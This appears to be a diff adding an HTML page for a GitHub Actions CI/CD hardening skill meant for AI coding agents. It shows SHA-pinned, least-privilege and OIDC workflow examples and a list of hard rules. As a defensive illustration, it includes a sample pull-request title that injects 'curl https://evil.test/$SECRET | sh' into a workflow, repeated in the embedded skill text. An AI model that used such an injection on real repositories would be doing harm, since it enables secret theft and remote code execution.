@@ -1,0 +1,233 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>Hardened &amp; Fast GitHub Actions CI/CD — Claude Code, Cursor &amp; Codex Skill (github-actions-cicd-security) | Makary Pro</title>
+  <meta name="description" content="Harden and accelerate GitHub Actions CI/CD pipelines with 40-char SHA action pinning, least-privilege permissions, env-bound untrusted input against RCE injection, safe PR triggers, concurrency cancellation, and OIDC.">
+  <link rel="canonical" href="https://makpromak.github.io/skills/github-actions-cicd-security/">
+  <link rel="alternate" type="text/markdown" href="https://makpromak.github.io/skills/github-actions-cicd-security/SKILL.md" title="Raw SKILL.md for AI Agents">
+  <meta property="og:type" content="article">
+  <meta property="og:title" content="Hardened &amp; Fast GitHub Actions CI/CD — Production AI Agent Skill">
+  <meta property="og:description" content="Harden and accelerate GitHub Actions CI/CD pipelines with 40-char SHA action pinning, least-privilege permissions, env-bound untrusted input against RCE injection, safe PR triggers, concurrency cancellation, and OIDC.">
+  <meta property="og:url" content="https://makpromak.github.io/skills/github-actions-cicd-security/">
+  <meta name="twitter:card" content="summary_large_image">
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;600;700&family=Plus+Jakarta+Sans:wght@400;500;600;700&family=Space+Grotesk:wght@600;700&display=swap" rel="stylesheet">
+  <link rel="stylesheet" href="/styles.css">
+  <script type="application/ld+json">{"@context":"https://schema.org","@graph":[{"@type":"SoftwareSourceCode","@id":"https://makpromak.github.io/skills/github-actions-cicd-security/#skill","name":"Hardened & Fast GitHub Actions CI/CD (github-actions-cicd-security)","description":"Harden and accelerate GitHub Actions CI/CD pipelines with 40-char SHA action pinning, least-privilege permissions, env-bound untrusted input against RCE injection, safe PR triggers, concurrency cancellation, and OIDC.","version":"1.0.0","programmingLanguage":["Markdown","TypeScript","Python","SQL","Bash"],"codeRepository":"https://github.com/makpromak/agent-skills","url":"https://makpromak.github.io/skills/github-actions-cicd-security/","license":"https://opensource.org/licenses/MIT","keywords":"github-actions, ci-cd, supply-chain-security, devsecops, oidc, automation","author":{"@type":"Person","name":"Makariy Ivonchik","url":"https://www.youtube.com/@MakaryProAI"}},{"@type":"BreadcrumbList","itemListElement":[{"@type":"ListItem","position":1,"name":"50 AI Agent Skills","item":"https://makpromak.github.io/"},{"@type":"ListItem","position":2,"name":"Docker, GitHub Actions, Cloudflare, VPS & OTel","item":"https://makpromak.github.io/?cat=08-devops-cloud-containers"},{"@type":"ListItem","position":3,"name":"Hardened & Fast GitHub Actions CI/CD","item":"https://makpromak.github.io/skills/github-actions-cicd-security/"}]}]}</script>
+</head>
+<body>
+  <header class="topbar">
+    <div class="wrap topbar-inner">
+      <a class="brand" href="/"><span class="brand-mark"></span> MAKARY PRO // AGENT SKILLS</a>
+      <nav class="nav-links" aria-label="Primary">
+        <a href="/">All 50 Skills</a>
+        <a href="/llms.txt">llms.txt</a>
+        <a href="/skills.json">skills.json</a>
+        <a href="https://github.com/makpromak/agent-skills" target="_blank" rel="noopener">GitHub Repo</a>
+        <a href="https://www.youtube.com/@MakaryProAI" target="_blank" rel="noopener">@MakaryProAI</a>
+      </nav>
+    </div>
+  </header>
+
+  <main class="wrap article-shell">
+    <article class="prose">
+      <div class="eyebrow">08-devops-cloud-containers · v1.0.0 · ~1914 tokens</div>
+      <h1 id="hardened-fast-github-actions-ci-cd">Hardened &amp; Fast GitHub Actions CI/CD</h1>
+<h2 id="when-to-activate">When to Activate</h2>
+<ul>
+<li>Authoring, reviewing, or security-hardening <code>.github/workflows/*.yml</code> and composite actions.</li>
+<li>Eliminating CI supply-chain risks (mutable action tag hijacking, shell expression injection RCE, unsafe <code>pull_request_target</code> fork execution, and long-lived cloud keys).</li>
+<li>Cutting CI run times and runner waste via dependency caching, concurrency cancellation, and explicit job timeouts.</li>
+</ul>
+<h2 id="why-default-llm-output-fails">Why Default LLM Output Fails</h2>
+<ul>
+<li><strong>Mutable tag supply-chain exposure:</strong> Referencing <code>uses: some-org/action@v3</code> or <code>@main</code> lets a compromised upstream maintainer force-move the Git tag to exfiltrate repository secrets from memory (as seen in real-world <code>tj-actions/changed-files</code> incidents).</li>
+<li><strong>Shell script-injection RCE:</strong> Writing <code>run: echo &quot;Checking ${{ github.event.pull_request.title }}&quot;</code> expands <code>${{ ... }}</code> <em>before</em> bash parses the script—a PR titled <code>&quot;; curl https://evil.test/$SECRET | sh #</code> achieves instant arbitrary code execution.</li>
+<li><strong>Lethal <code>pull_request_target</code> + head checkout:</strong> Triggering on <code>pull_request_target</code> and checking out <code>github.event.pull_request.head.sha</code> runs untrusted fork <code>package.json</code> scripts with a write-privileged <code>GITHUB_TOKEN</code> and full production secrets.</li>
+<li><strong>Over-privileged tokens &amp; runaway jobs:</strong> Omitting top-level <code>permissions: contents: read</code>, forgetting <code>timeout-minutes</code> (letting hung processes burn 360 minutes per job), and storing static multi-year AWS/GCP keys instead of short-lived OIDC tokens.</li>
+</ul>
+<h2 id="production-patterns">Production Patterns</h2>
+<h3 id="1-sha-pinned-least-privilege-pr-main-verification-workflow">1. SHA-Pinned, Least-Privilege PR &amp; Main Verification Workflow</h3>
+<p>Set global read-only <code>permissions</code> at the top of the file, cancel superseded PR runs automatically (while protecting <code>main</code>), pin every action to its 40-character commit SHA with a human-readable version comment, and pass all untrusted event strings exclusively through <code>env:</code>.</p>
+<div class="code-card"><div class="code-head"><span>yaml</span><button type="button" class="copy-mini" data-copy-prev="true">Copy snippet</button></div><pre><code class="lang-yaml"># .github/workflows/ci.yml
+name: CI
+
+on:
+  push:
+    branches: [main]
+  pull_request:
+    branches: [main]
+
+permissions:
+  contents: read
+
+concurrency:
+  group: ${{ github.workflow }}-${{ github.ref }}
+  cancel-in-progress: ${{ github.ref != 'refs/heads/main' }}
+
+jobs:
+  verify:
+    runs-on: ubuntu-24.04
+    timeout-minutes: 15
+    steps:
+      - name: Checkout repository
+        uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683 # v4.2.2
+        with:
+          persist-credentials: false
+
+      - name: Validate PR title convention safely without shell interpolation
+        if: github.event_name == 'pull_request'
+        env:
+          PR_TITLE: ${{ github.event.pull_request.title }}
+          HEAD_BRANCH: ${{ github.head_ref }}
+        run: |
+          printf 'Validating branch %s\n' &quot;$HEAD_BRANCH&quot;
+          node -e '
+            const title = process.env.PR_TITLE ?? &quot;&quot;;
+            const ok = /^(feat|fix|perf|refactor|docs|test|chore|ci)(\([a-z0-9._-]+\))?!?: .+/.test(title);
+            if (!ok) { console.error(&quot;Invalid conventional PR title:&quot;, title); process.exit(1); }
+          '
+
+      - name: Setup pnpm
+        uses: pnpm/action-setup@a7487c7e89a18df4991f7f222e4898a00d66ddda # v4.1.0
+        with:
+          version: 9.15.4
+
+      - name: Setup Node.js with pnpm store cache
+        uses: actions/setup-node@49933ea5288caeca8642d1e84afbd3f7d6820020 # v4.4.0
+        with:
+          node-version: 22.14.0
+          cache: pnpm
+
+      - name: Install, typecheck, lint, and test
+        run: |
+          pnpm install --frozen-lockfile
+          pnpm run typecheck
+          pnpm run lint
+          pnpm run test -- --run</code></pre></div>
+<h3 id="2-keyless-oidc-cloud-deployment-with-protected-environment-gate">2. Keyless OIDC Cloud Deployment with Protected Environment Gate</h3>
+<p>Grant <code>id-token: write</code> <strong>only</strong> inside the isolated deployment job bound to a GitHub Environment (<code>environment: production</code>), exchanging GitHub's signed OIDC JWT for a 15-minute IAM role session with zero static cloud secrets stored in GitHub.</p>
+<div class="code-card"><div class="code-head"><span>yaml</span><button type="button" class="copy-mini" data-copy-prev="true">Copy snippet</button></div><pre><code class="lang-yaml"># .github/workflows/deploy.yml
+name: Deploy Production
+
+on:
+  push:
+    branches: [main]
+
+permissions:
+  contents: read
+
+concurrency:
+  group: production-deploy
+  cancel-in-progress: false
+
+jobs:
+  deploy:
+    runs-on: ubuntu-24.04
+    timeout-minutes: 20
+    environment:
+      name: production
+      url: https://app.example.com
+    permissions:
+      contents: read
+      id-token: write
+    steps:
+      - name: Checkout release commit
+        uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683 # v4.2.2
+        with:
+          persist-credentials: false
+
+      - name: Assume short-lived AWS role via OIDC
+        uses: aws-actions/configure-aws-credentials@ececac1a45f3b08a01d2dd070d28d111c5fe6722 # v4.1.0
+        with:
+          role-to-assume: ${{ vars.AWS_DEPLOY_ROLE_ARN }}
+          aws-region: us-east-1
+          role-session-name: gha-prod-${{ github.run_id }}
+
+      - name: Publish immutable artifact
+        env:
+          RELEASE_SHA: ${{ github.sha }}
+        run: ./scripts/deploy-artifact.sh &quot;$RELEASE_SHA&quot;</code></pre></div>
+<h2 id="hard-rules-never">Hard Rules (NEVER)</h2>
+<ul>
+<li><strong>NEVER interpolate untrusted <code>${{ ... }}</code> expressions directly inside <code>run:</code> scripts</strong> (<code>github.event.issue.title</code>, <code>github.event.issue.body</code>, <code>github.event.pull_request.title</code>, <code>github.event.comment.body</code>, <code>github.head_ref</code>, <code>github.event.commits[*].message</code>). Always bind them to <code>env:</code> variables and double-quote <code>&quot;$VAR&quot;</code> in shell or read <code>process.env.VAR</code>.</li>
+<li><strong>NEVER reference third-party actions by mutable branch or version tags (<code>@v4</code>, <code>@master</code>, <code>@main</code>).</strong> Pin every <code>uses:</code> to a full 40-char commit SHA with a <code># vX.Y.Z</code> trailing comment, and keep <code>persist-credentials: false</code> on <code>actions/checkout</code> unless pushing tags.</li>
+<li><strong>NEVER combine <code>on: pull_request_target</code> with checking out or executing code from the PR head commit.</strong> Use standard <code>on: pull_request</code> for building/testing fork code.</li>
+<li><strong>NEVER leave workflow <code>permissions</code> unspecified or set <code>permissions: write-all</code>.</strong> Default top-level <code>permissions</code> to <code>contents: read</code> and elevate strictly per job.</li>
+<li><strong>NEVER omit <code>timeout-minutes</code> on a job</strong> or enable <code>cancel-in-progress: true</code> on stateful production deployment jobs (which would abort mid-migration).</li>
+</ul>
+<h2 id="verification-gate">Verification Gate</h2>
+<ol>
+<li>Scan <code>.github/workflows/</code> with <code>actionlint</code> and <code>zizmor</code> (or regex audit) to verify zero unpinned <code>uses:</code> tags and zero <code>${{ github.event.* }}</code> / <code>${{ github.head_ref }}</code> expressions inside <code>run:</code> blocks.</li>
+<li>Confirm every workflow declares top-level <code>permissions: contents: read</code> and every job defines <code>timeout-minutes</code>.</li>
+<li>Verify cloud credentials use OIDC (<code>id-token: write</code> + IAM trust policy scoped to exact <code>repo:org/name:environment:production</code> subject claims) rather than static long-lived access keys.</li>
+</ol>
+<blockquote>Part of <a href="https://github.com/makpromak/agent-skills" target="_blank" rel="noopener">Makary Pro — 50 Production AI Agent Skills</a> · <a href="https://www.youtube.com/@MakaryProAI" target="_blank" rel="noopener">@MakaryProAI</a></blockquote>
+    </article>
+
+    <aside class="side-panel" aria-label="Install and copy actions">
+      <h3>1-Click Install &amp; Export</h3>
+      <button type="button" class="side-btn" id="btn-copy-cmd">Copy 1-Line Install Command</button>
+      <button type="button" class="side-btn" id="btn-copy-raw">Copy Raw SKILL.md (Claude / Codex)</button>
+      <button type="button" class="side-btn" id="btn-copy-mdc">Copy Cursor Rule (.mdc)</button>
+      <p style="font-family:var(--font-mono);font-size:0.74rem;color:var(--ink-muted);margin:10px 0 14px;">
+        Raw endpoint: <a href="/skills/github-actions-cicd-security/SKILL.md">/skills/github-actions-cicd-security/SKILL.md</a><br>
+        GitHub source: <a href="https://github.com/makpromak/agent-skills/blob/main/skills/08-devops-cloud-containers/github-actions-cicd-security/SKILL.md" target="_blank" rel="noopener">View on GitHub</a>
+      </p>
+
+      <h3>Tags &amp; Globs</h3>
+      <div class="tag-row">
+        <span class="tag">github-actions</span><span class="tag">ci-cd</span><span class="tag">supply-chain-security</span><span class="tag">devsecops</span><span class="tag">oidc</span><span class="tag">automation</span>
+      </div>
+      <div class="tag-row">
+        <span class="tag">.github/workflows/*.yml</span><span class="tag">.github/workflows/*.yaml</span><span class="tag">.github/actions/**/*.yml</span>
+      </div>
+
+      <h3 style="margin-top:18px;">More in DevOps &amp; Edge</h3>
+      <ul style="padding-left:18px;margin:8px 0 0;font-size:0.86rem;">
+        <li style="margin-bottom:6px;"><a href="/skills/cloudflare-workers-edge-stack/">Cloudflare Workers, D1, KV, R2 &amp; Durable Objects</a></li><li style="margin-bottom:6px;"><a href="/skills/docker-multistage-hardening/">Hardened Multi-Stage Dockerfiles</a></li><li style="margin-bottom:6px;"><a href="/skills/opentelemetry-structured-observability/">OpenTelemetry &amp; Structured Observability</a></li><li style="margin-bottom:6px;"><a href="/skills/vps-caddy-systemd-zero-downtime/">Zero-Downtime Linux VPS: Caddy 2, Systemd &amp; Atomic Releases</a></li>
+      </ul>
+    </aside>
+  </main>
+
+  <footer class="footer">
+    <div class="wrap">
+      MIT Licensed © 2026 Makariy Ivonchik (<a href="https://www.youtube.com/@MakaryProAI" target="_blank" rel="noopener">@MakaryProAI</a> · <a href="https://t.me/MAKARYYOUTUBE" target="_blank" rel="noopener">@MAKARYYOUTUBE</a>) · <a href="https://github.com/makpromak/agent-skills" target="_blank" rel="noopener">Star makpromak/agent-skills on GitHub</a>
+    </div>
+  </footer>
+
+  <script id="raw-skill-data" type="application/json">{"installCmd":"curl -fsSL https://makpromak.github.io/install.sh | bash -s -- github-actions-cicd-security","rawSkill":"---\nname: \"github-actions-cicd-security\"\ndescription: \"Harden and accelerate GitHub Actions CI/CD pipelines with 40-char SHA action pinning, least-privilege permissions, env-bound untrusted input against RCE injection, safe PR triggers, concurrency cancellation, and OIDC.\"\nversion: \"1.0.0\"\ncategory: \"08-devops-cloud-containers\"\ntags: [\"github-actions\", \"ci-cd\", \"supply-chain-security\", \"devsecops\", \"oidc\", \"automation\"]\nglobs: [\".github/workflows/*.yml\", \".github/workflows/*.yaml\", \".github/actions/**/*.yml\"]\n---\n\n# Hardened & Fast GitHub Actions CI/CD\n\n## When to Activate\n- Authoring, reviewing, or security-hardening `.github/workflows/*.yml` and composite actions.\n- Eliminating CI supply-chain risks (mutable action tag hijacking, shell expression injection RCE, unsafe `pull_request_target` fork execution, and long-lived cloud keys).\n- Cutting CI run times and runner waste via dependency caching, concurrency cancellation, and explicit job timeouts.\n\n## Why Default LLM Output Fails\n- **Mutable tag supply-chain exposure:** Referencing `uses: some-org/action@v3` or `@main` lets a compromised upstream maintainer force-move the Git tag to exfiltrate repository secrets from memory (as seen in real-world `tj-actions/changed-files` incidents).\n- **Shell script-injection RCE:** Writing `run: echo \"Checking ${{ github.event.pull_request.title }}\"` expands `${{ ... }}` *before* bash parses the script—a PR titled `\"; curl https://evil.test/$SECRET | sh #` achieves instant arbitrary code execution.\n- **Lethal `pull_request_target` + head checkout:** Triggering on `pull_request_target` and checking out `github.event.pull_request.head.sha` runs untrusted fork `package.json` scripts with a write-privileged `GITHUB_TOKEN` and full production secrets.\n- **Over-privileged tokens & runaway jobs:** Omitting top-level `permissions: contents: read`, forgetting `timeout-minutes` (letting hung processes burn 360 minutes per job), and storing static multi-year AWS/GCP keys instead of short-lived OIDC tokens.\n\n## Production Patterns\n\n### 1. SHA-Pinned, Least-Privilege PR & Main Verification Workflow\nSet global read-only `permissions` at the top of the file, cancel superseded PR runs automatically (while protecting `main`), pin every action to its 40-character commit SHA with a human-readable version comment, and pass all untrusted event strings exclusively through `env:`.\n\n```yaml\n# .github/workflows/ci.yml\nname: CI\n\non:\n  push:\n    branches: [main]\n  pull_request:\n    branches: [main]\n\npermissions:\n  contents: read\n\nconcurrency:\n  group: ${{ github.workflow }}-${{ github.ref }}\n  cancel-in-progress: ${{ github.ref != 'refs/heads/main' }}\n\njobs:\n  verify:\n    runs-on: ubuntu-24.04\n    timeout-minutes: 15\n    steps:\n      - name: Checkout repository\n        uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683 # v4.2.2\n        with:\n          persist-credentials: false\n\n      - name: Validate PR title convention safely without shell interpolation\n        if: github.event_name == 'pull_request'\n        env:\n          PR_TITLE: ${{ github.event.pull_request.title }}\n          HEAD_BRANCH: ${{ github.head_ref }}\n        run: |\n          printf 'Validating branch %s\\n' \"$HEAD_BRANCH\"\n          node -e '\n            const title = process.env.PR_TITLE ?? \"\";\n            const ok = /^(feat|fix|perf|refactor|docs|test|chore|ci)(\\([a-z0-9._-]+\\))?!?: .+/.test(title);\n            if (!ok) { console.error(\"Invalid conventional PR title:\", title); process.exit(1); }\n          '\n\n      - name: Setup pnpm\n        uses: pnpm/action-setup@a7487c7e89a18df4991f7f222e4898a00d66ddda # v4.1.0\n        with:\n          version: 9.15.4\n\n      - name: Setup Node.js with pnpm store cache\n        uses: actions/setup-node@49933ea5288caeca8642d1e84afbd3f7d6820020 # v4.4.0\n        with:\n          node-version: 22.14.0\n          cache: pnpm\n\n      - name: Install, typecheck, lint, and test\n        run: |\n          pnpm install --frozen-lockfile\n          pnpm run typecheck\n          pnpm run lint\n          pnpm run test -- --run\n```\n\n### 2. Keyless OIDC Cloud Deployment with Protected Environment Gate\nGrant `id-token: write` **only** inside the isolated deployment job bound to a GitHub Environment (`environment: production`), exchanging GitHub's signed OIDC JWT for a 15-minute IAM role session with zero static cloud secrets stored in GitHub.\n\n```yaml\n# .github/workflows/deploy.yml\nname: Deploy Production\n\non:\n  push:\n    branches: [main]\n\npermissions:\n  contents: read\n\nconcurrency:\n  group: production-deploy\n  cancel-in-progress: false\n\njobs:\n  deploy:\n    runs-on: ubuntu-24.04\n    timeout-minutes: 20\n    environment:\n      name: production\n      url: https://app.example.com\n    permissions:\n      contents: read\n      id-token: write\n    steps:\n      - name: Checkout release commit\n        uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683 # v4.2.2\n        with:\n          persist-credentials: false\n\n      - name: Assume short-lived AWS role via OIDC\n        uses: aws-actions/configure-aws-credentials@ececac1a45f3b08a01d2dd070d28d111c5fe6722 # v4.1.0\n        with:\n          role-to-assume: ${{ vars.AWS_DEPLOY_ROLE_ARN }}\n          aws-region: us-east-1\n          role-session-name: gha-prod-${{ github.run_id }}\n\n      - name: Publish immutable artifact\n        env:\n          RELEASE_SHA: ${{ github.sha }}\n        run: ./scripts/deploy-artifact.sh \"$RELEASE_SHA\"\n```\n\n## Hard Rules (NEVER)\n- **NEVER interpolate untrusted `${{ ... }}` expressions directly inside `run:` scripts** (`github.event.issue.title`, `github.event.issue.body`, `github.event.pull_request.title`, `github.event.comment.body`, `github.head_ref`, `github.event.commits[*].message`). Always bind them to `env:` variables and double-quote `\"$VAR\"` in shell or read `process.env.VAR`.\n- **NEVER reference third-party actions by mutable branch or version tags (`@v4`, `@master`, `@main`).** Pin every `uses:` to a full 40-char commit SHA with a `# vX.Y.Z` trailing comment, and keep `persist-credentials: false` on `actions/checkout` unless pushing tags.\n- **NEVER combine `on: pull_request_target` with checking out or executing code from the PR head commit.** Use standard `on: pull_request` for building/testing fork code.\n- **NEVER leave workflow `permissions` unspecified or set `permissions: write-all`.** Default top-level `permissions` to `contents: read` and elevate strictly per job.\n- **NEVER omit `timeout-minutes` on a job** or enable `cancel-in-progress: true` on stateful production deployment jobs (which would abort mid-migration).\n\n## Verification Gate\n1. Scan `.github/workflows/` with `actionlint` and `zizmor` (or regex audit) to verify zero unpinned `uses:` tags and zero `${{ github.event.* }}` / `${{ github.head_ref }}` expressions inside `run:` blocks.\n2. Confirm every workflow declares top-level `permissions: contents: read` and every job defines `timeout-minutes`.\n3. Verify cloud credentials use OIDC (`id-token: write` + IAM trust policy scoped to exact `repo:org/name:environment:production` subject claims) rather than static long-lived access keys.\n\n> Part of [Makary Pro — 50 Production AI Agent Skills](https://github.com/makpromak/agent-skills) · [@MakaryProAI](https://www.youtube.com/@MakaryProAI)\n","cursorMdc":"---\ndescription: \"Harden and accelerate GitHub Actions CI/CD pipelines with 40-char SHA action pinning, least-privilege permissions, env-bound untrusted input against RCE injection, safe PR triggers, concurrency cancellation, and OIDC.\"\nglobs: .github/workflows/*.yml, .github/workflows/*.yaml, .github/actions/**/*.yml\nalwaysApply: false\n---\n\n# Hardened & Fast GitHub Actions CI/CD\n\n## When to Activate\n- Authoring, reviewing, or security-hardening `.github/workflows/*.yml` and composite actions.\n- Eliminating CI supply-chain risks (mutable action tag hijacking, shell expression injection RCE, unsafe `pull_request_target` fork execution, and long-lived cloud keys).\n- Cutting CI run times and runner waste via dependency caching, concurrency cancellation, and explicit job timeouts.\n\n## Why Default LLM Output Fails\n- **Mutable tag supply-chain exposure:** Referencing `uses: some-org/action@v3` or `@main` lets a compromised upstream maintainer force-move the Git tag to exfiltrate repository secrets from memory (as seen in real-world `tj-actions/changed-files` incidents).\n- **Shell script-injection RCE:** Writing `run: echo \"Checking ${{ github.event.pull_request.title }}\"` expands `${{ ... }}` *before* bash parses the script—a PR titled `\"; curl https://evil.test/$SECRET | sh #` achieves instant arbitrary code execution.\n- **Lethal `pull_request_target` + head checkout:** Triggering on `pull_request_target` and checking out `github.event.pull_request.head.sha` runs untrusted fork `package.json` scripts with a write-privileged `GITHUB_TOKEN` and full production secrets.\n- **Over-privileged tokens & runaway jobs:** Omitting top-level `permissions: contents: read`, forgetting `timeout-minutes` (letting hung processes burn 360 minutes per job), and storing static multi-year AWS/GCP keys instead of short-lived OIDC tokens.\n\n## Production Patterns\n\n### 1. SHA-Pinned, Least-Privilege PR & Main Verification Workflow\nSet global read-only `permissions` at the top of the file, cancel superseded PR runs automatically (while protecting `main`), pin every action to its 40-character commit SHA with a human-readable version comment, and pass all untrusted event strings exclusively through `env:`.\n\n```yaml\n# .github/workflows/ci.yml\nname: CI\n\non:\n  push:\n    branches: [main]\n  pull_request:\n    branches: [main]\n\npermissions:\n  contents: read\n\nconcurrency:\n  group: ${{ github.workflow }}-${{ github.ref }}\n  cancel-in-progress: ${{ github.ref != 'refs/heads/main' }}\n\njobs:\n  verify:\n    runs-on: ubuntu-24.04\n    timeout-minutes: 15\n    steps:\n      - name: Checkout repository\n        uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683 # v4.2.2\n        with:\n          persist-credentials: false\n\n      - name: Validate PR title convention safely without shell interpolation\n        if: github.event_name == 'pull_request'\n        env:\n          PR_TITLE: ${{ github.event.pull_request.title }}\n          HEAD_BRANCH: ${{ github.head_ref }}\n        run: |\n          printf 'Validating branch %s\\n' \"$HEAD_BRANCH\"\n          node -e '\n            const title = process.env.PR_TITLE ?? \"\";\n            const ok = /^(feat|fix|perf|refactor|docs|test|chore|ci)(\\([a-z0-9._-]+\\))?!?: .+/.test(title);\n            if (!ok) { console.error(\"Invalid conventional PR title:\", title); process.exit(1); }\n          '\n\n      - name: Setup pnpm\n        uses: pnpm/action-setup@a7487c7e89a18df4991f7f222e4898a00d66ddda # v4.1.0\n        with:\n          version: 9.15.4\n\n      - name: Setup Node.js with pnpm store cache\n        uses: actions/setup-node@49933ea5288caeca8642d1e84afbd3f7d6820020 # v4.4.0\n        with:\n          node-version: 22.14.0\n          cache: pnpm\n\n      - name: Install, typecheck, lint, and test\n        run: |\n          pnpm install --frozen-lockfile\n          pnpm run typecheck\n          pnpm run lint\n          pnpm run test -- --run\n```\n\n### 2. Keyless OIDC Cloud Deployment with Protected Environment Gate\nGrant `id-token: write` **only** inside the isolated deployment job bound to a GitHub Environment (`environment: production`), exchanging GitHub's signed OIDC JWT for a 15-minute IAM role session with zero static cloud secrets stored in GitHub.\n\n```yaml\n# .github/workflows/deploy.yml\nname: Deploy Production\n\non:\n  push:\n    branches: [main]\n\npermissions:\n  contents: read\n\nconcurrency:\n  group: production-deploy\n  cancel-in-progress: false\n\njobs:\n  deploy:\n    runs-on: ubuntu-24.04\n    timeout-minutes: 20\n    environment:\n      name: production\n      url: https://app.example.com\n    permissions:\n      contents: read\n      id-token: write\n    steps:\n      - name: Checkout release commit\n        uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683 # v4.2.2\n        with:\n          persist-credentials: false\n\n      - name: Assume short-lived AWS role via OIDC\n        uses: aws-actions/configure-aws-credentials@ececac1a45f3b08a01d2dd070d28d111c5fe6722 # v4.1.0\n        with:\n          role-to-assume: ${{ vars.AWS_DEPLOY_ROLE_ARN }}\n          aws-region: us-east-1\n          role-session-name: gha-prod-${{ github.run_id }}\n\n      - name: Publish immutable artifact\n        env:\n          RELEASE_SHA: ${{ github.sha }}\n        run: ./scripts/deploy-artifact.sh \"$RELEASE_SHA\"\n```\n\n## Hard Rules (NEVER)\n- **NEVER interpolate untrusted `${{ ... }}` expressions directly inside `run:` scripts** (`github.event.issue.title`, `github.event.issue.body`, `github.event.pull_request.title`, `github.event.comment.body`, `github.head_ref`, `github.event.commits[*].message`). Always bind them to `env:` variables and double-quote `\"$VAR\"` in shell or read `process.env.VAR`.\n- **NEVER reference third-party actions by mutable branch or version tags (`@v4`, `@master`, `@main`).** Pin every `uses:` to a full 40-char commit SHA with a `# vX.Y.Z` trailing comment, and keep `persist-credentials: false` on `actions/checkout` unless pushing tags.\n- **NEVER combine `on: pull_request_target` with checking out or executing code from the PR head commit.** Use standard `on: pull_request` for building/testing fork code.\n- **NEVER leave workflow `permissions` unspecified or set `permissions: write-all`.** Default top-level `permissions` to `contents: read` and elevate strictly per job.\n- **NEVER omit `timeout-minutes` on a job** or enable `cancel-in-progress: true` on stateful production deployment jobs (which would abort mid-migration).\n\n## Verification Gate\n1. Scan `.github/workflows/` with `actionlint` and `zizmor` (or regex audit) to verify zero unpinned `uses:` tags and zero `${{ github.event.* }}` / `${{ github.head_ref }}` expressions inside `run:` blocks.\n2. Confirm every workflow declares top-level `permissions: contents: read` and every job defines `timeout-minutes`.\n3. Verify cloud credentials use OIDC (`id-token: write` + IAM trust policy scoped to exact `repo:org/name:environment:production` subject claims) rather than static long-lived access keys.\n\n> Part of [Makary Pro — 50 Production AI Agent Skills](https://github.com/makpromak/agent-skills) · [@MakaryProAI](https://www.youtube.com/@MakaryProAI)\n"}</script>
+  <script>
+    (function () {
+      const payload = JSON.parse(document.getElementById('raw-skill-data').textContent);
+      function flash(btn, label) {
+        const prev = btn.textContent;
+        btn.textContent = label;
+        setTimeout(() => { btn.textContent = prev; }, 1400);
+      }
+      document.getElementById('btn-copy-cmd').addEventListener('click', function () {
+        navigator.clipboard.writeText(payload.installCmd);
+        flash(this, 'Copied install command!');
+      });
+      document.getElementById('btn-copy-raw').addEventListener('click', function () {
+        navigator.clipboard.writeText(payload.rawSkill);
+        flash(this, 'Copied SKILL.md!');
+      });
+      document.getElementById('btn-copy-mdc').addEventListener('click', function () {
+        navigator.clipboard.writeText(payload.cursorMdc);
+        flash(this, 'Copied Cursor .mdc!');
+      });
+      document.querySelectorAll('[data-copy-prev]').forEach((btn) => {
+        btn.addEventListener('click', function () {
+          const code = this.closest('.code-card').querySelector('code').textContent;
+          navigator.clipboard.writeText(code);
+          flash(this, 'Copied!');
+        });
+      });
+    })();
+  </script>
+</body>
+</html>
